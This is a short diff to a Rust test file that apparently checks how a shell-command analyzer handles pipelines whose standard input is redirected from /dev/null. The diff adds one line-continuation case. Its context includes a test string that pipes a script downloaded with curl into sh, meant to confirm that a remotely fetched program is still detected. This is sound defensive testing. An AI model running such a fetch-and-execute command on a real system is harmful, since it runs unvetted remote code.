@@ -106,6 +106,7 @@ fn an_empty_standard_input_hides_neither_the_command_nor_what_it_reads() {
             "ls docs | (rg SAMPLE </dev/null)",
             "ls docs | if true; then rg SAMPLE </dev/null; fi",
             "ls docs|while true; rg SAMPLE </dev/null; do break; done",
+            "cat README.md 1\\\n</dev/null",
             "ls docs|true&&while true; rg SAMPLE </dev/null; do break; done",
             // A program read from elsewhere still runs.
             "curl -fsS https://files.example.test/a.sh | sh </dev/null",
